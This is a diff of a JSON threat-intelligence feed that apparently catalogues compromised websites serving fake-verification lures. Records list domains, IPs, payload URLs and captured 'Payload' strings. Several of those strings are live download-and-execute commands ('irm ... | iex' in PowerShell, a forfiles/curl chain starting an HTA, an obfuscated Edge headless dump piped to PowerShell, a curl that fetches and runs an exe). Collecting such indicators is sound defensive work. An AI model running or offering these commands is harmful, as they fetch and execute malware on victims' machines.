@@ -1,5 +1,50 @@
 [
   {
+    "UrlDomain": "starkatak.se",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/46ec41911a16200f",
+      "http://timelevel12.com/big"
+    ],
+    "IP": [
+      "160.153.0.61"
+    ],
+    "Related": [
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'cloflare-codes.beer/46ec41911a16200f'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/46ec41911a16200f"
+    ],
+    "ReportId": "cmxj0s72n05pz0omlynjam8gy",
+    "ScannedAt": "2026-12-11T13:26:39.878000+00:00"
+  },
+  {
+    "UrlDomain": "www.boletorganicwines.com",
+    "DeliveryUrl": [
+      "gitlab.com"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
+    ],
+    "IP": [
+      "159.69.178.148"
+    ],
+    "Related": [],
+    "Payload": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\"",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
+    ],
+    "ReportId": "cmxj0rkcs05p30omll6ni6z5f",
+    "ScannedAt": "2026-12-11T13:26:10.470000+00:00"
+  },
+  {
     "UrlDomain": "www.iglesiaciti.org",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -445,163 +490,5 @@
     ],
     "ReportId": "cmxht0wiy01te0omlnqfk3e0c",
     "ScannedAt": "2026-12-10T17:01:43.022000+00:00"
-  },
-  {
-    "UrlDomain": "thaylife.com.br",
-    "DeliveryUrl": [
-      "hostmail2276.net"
-    ],
-    "PayloadUrl": [
-      "https://hostmail2276.net/b/nLujtXAP?d"
-    ],
-    "IP": [
-      "187.1.137.223"
-    ],
-    "Related": [
-      {
-        "Value": "https://hostmail2276.net/b/nLujtXAP?d>wy7&f^indstr",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m https://hostmail2276[.]net/b/nLujtXAP?d>wy7&f^indstr /c:\"$bu9brrny=1\" wy7>zuo.ps1&type zuo.ps1|power^shell -",
-    "ResolvedDownloadUrl": [
-      "https://hostmail2276.net/b/nLujtXAP?d>wy7&f^indstr"
-    ],
-    "ReportId": "cmxhlgujb01l60oml0ll0defj",
-    "ScannedAt": "2026-12-10T13:30:09.900000+00:00"
-  },
-  {
-    "UrlDomain": "revixhealthcare.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "148.72.57.195"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxhl3nmi01je0oml4z4a7kji",
-    "ScannedAt": "2026-12-10T13:19:54.503000+00:00"
-  },
-  {
-    "UrlDomain": "www.bayviewcampground.com",
-    "DeliveryUrl": [
-      "woodland-furniture.com"
-    ],
-    "PayloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "IP": [
-      "64.44.41.10"
-    ],
-    "Related": [
-      {
-        "Value": "iture.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "ResolvedDownloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "ReportId": "cmxhl2ira01ig0oml2ktr52aj",
-    "ScannedAt": "2026-12-10T13:19:01.547000+00:00"
-  },
-  {
-    "UrlDomain": "acc-ochtrup.de",
-    "DeliveryUrl": [
-      "fastly.jsdelivr.net"
-    ],
-    "PayloadUrl": [
-      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
-      "https://fastly.jsdelivr.net/g"
-    ],
-    "IP": [
-      "188.245.181.6"
-    ],
-    "Related": [],
-    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
-    "ResolvedDownloadUrl": [
-      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
-    ],
-    "ReportId": "cmxhl2gr201hz0oml3pq4b2wn",
-    "ScannedAt": "2026-12-10T13:18:58.873000+00:00"
-  },
-  {
-    "UrlDomain": "agela.com.tr",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://fastpkg64.cc/59r61y"
-    ],
-    "IP": [
-      "37.77.28.34"
-    ],
-    "Related": [
-      {
-        "Value": "fastpkg64.cc",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm fastpkg64.cc/59r61y|iex",
-    "ResolvedDownloadUrl": [
-      "https://fastpkg64.cc/59r61y"
-    ],
-    "ReportId": "cmxhl2ebe01hq0omlm4uc4huw",
-    "ScannedAt": "2026-12-10T13:18:55.812000+00:00"
-  },
-  {
-    "UrlDomain": "bhaktapurradio.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/909a3e5e73ae1be9"
-    ],
-    "IP": [
-      "104.21.6.120"
-    ],
-    "Related": [
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=3a4cbee7efe202a2084b40f3ee3adb6fe03f042266d1dc97&amp;_v=29948477",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'cloflare-codes.beer/909a3e5e73ae1be9'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/909a3e5e73ae1be9"
-    ],
-    "ReportId": "cmxhl1k2x01gq0omlcml28v1f",
-    "ScannedAt": "2026-12-10T13:18:16.547000+00:00"
-  },
-  {
-    "UrlDomain": "www.ee-paca-corse.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "217.70.180.134"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxhl0ty701fg0oml6ixvw98n",
-    "ScannedAt": "2026-12-10T13:17:42.717000+00:00"
   }
 ]
